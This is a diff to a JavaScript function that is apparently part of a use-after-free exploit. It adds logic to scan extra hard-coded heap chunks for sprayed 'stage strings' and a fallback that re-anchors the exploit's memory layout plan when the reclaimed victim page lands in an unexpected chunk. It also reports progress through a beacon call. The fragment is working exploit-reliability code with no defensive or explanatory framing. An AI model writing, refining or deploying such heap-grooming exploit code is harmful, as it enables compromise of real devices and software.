@@ -1600,7 +1600,10 @@ function run_preplaced_graph(idx, plan) {
           // Only scan chunks known to be mapped: the victim chunk itself and
           // the core heap chunks seen in every boot (0x1000000000 is unmapped).
           const vc = victim_table - (victim_table % CHUNK_SIZE);
-          const list = [vc, 0x1001b00000, 0x1000100000, 0x1000200000, 0x1000300000, 0x1001c00000, 0x1001d00000, 0x1001900000, 0x1001800000, 0x1001e00000, 0x1001f00000];
+          // Stage strings spray in the carrier wrapper's chunk, which differs from
+          // the victim-table chunk when the UAF reclaim is non-adjacent (fat-boot displacement).
+          const wc = early_wrapper ? early_wrapper - (early_wrapper % CHUNK_SIZE) : 0;
+          const list = [vc, wc, 0x1001a00000, 0x1001b00000, 0x1000100000, 0x1000200000, 0x1000300000, 0x1001c00000, 0x1001d00000, 0x1001900000, 0x1001800000, 0x1001e00000, 0x1001f00000];
           const seenC = {};
           for (let li = 0; li < list.length; li++) {
             const cb3 = list[li];
@@ -1618,6 +1621,28 @@ function run_preplaced_graph(idx, plan) {
           }
           return 0;
         };
+        // Whole-chunk displacement: the winner's victim table reclaimed a page in a
+        // different chunk than the one the stage strings sprayed into, so no page0-local
+        // candidate matched. Re-anchor page0 to the page that actually holds marker 0.
+        if (!bestPlan) {
+          const ra0 = findMarker(STAGE_MARKERS[0], STAGE_MARKERS_2[0]);
+          if (ra0) {
+            const raBase0 = ra0 - 20 - MARKER_OFFSET;
+            const raPage0 = page_base_of(raBase0);
+            for (let g = idx - span; g <= idx + span; g++) {
+              if (g < 0 || g + 5 >= STREAM_PAIR_COUNT) continue;
+              const cand = make_phase_plan(plan.branch, raPage0, g);
+              if (cand.all_bases[0] !== raBase0) continue;
+              const res = try_candidate(cand); // validates markers in order, clears ranges
+              bestPlan = cand;
+              bestAt = plan.branch + 'R@' + g;
+              bestReached = res.reached;
+              bestFailMi = res.failMi;
+              break;
+            }
+            send_beacon_sync('STAGE_REANCHOR', 'a0=0x' + hex64(ra0) + '|page0=0x' + hex64(raPage0) + '|reached=' + bestReached);
+          }
+        }
         // Self-test the page-vector oracle on a mapped page that is known to
         // hold a matched marker (from the mask above).
         if (bestPlan && mask.indexOf('1') >= 0) {
